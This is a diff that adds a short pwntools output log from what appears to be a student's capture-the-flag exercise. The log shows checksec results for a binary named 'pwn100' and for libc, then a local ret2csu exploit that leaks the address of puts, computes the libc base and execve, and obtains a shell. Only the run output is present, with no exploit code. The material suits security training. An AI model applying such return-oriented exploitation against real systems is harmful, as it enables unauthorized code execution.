@@ -1,0 +1,20 @@
+[*] '/home/user/Doubao/chats/38456889635657474/ex2A/王恩泽_202628007329016_ex2A_src/07_ret2csu_pwn100/pwn100'
+    Arch:       amd64-64-little
+    RELRO:      Partial RELRO
+    Stack:      No canary found
+    NX:         NX enabled
+    PIE:        No PIE (0x400000)
+[*] '/lib/x86_64-linux-gnu/libc.so.6'
+    Arch:       amd64-64-little
+    RELRO:      Partial RELRO
+    Stack:      Canary found
+    NX:         NX enabled
+    PIE:        PIE enabled
+    SHSTK:      Enabled
+    IBT:        Enabled
+[x] Starting local process './pwn100'
+[+] Starting local process './pwn100': pid 2346
+[*] puts @ 0x7f77e98cdda0
+[+] libc base = 0x7f77e984d000, execve = 0x7f77e9937fc0
+[+] ret2csu (pwn100): shell obtained!
+[*] Stopped process './pwn100' (pid 2346)
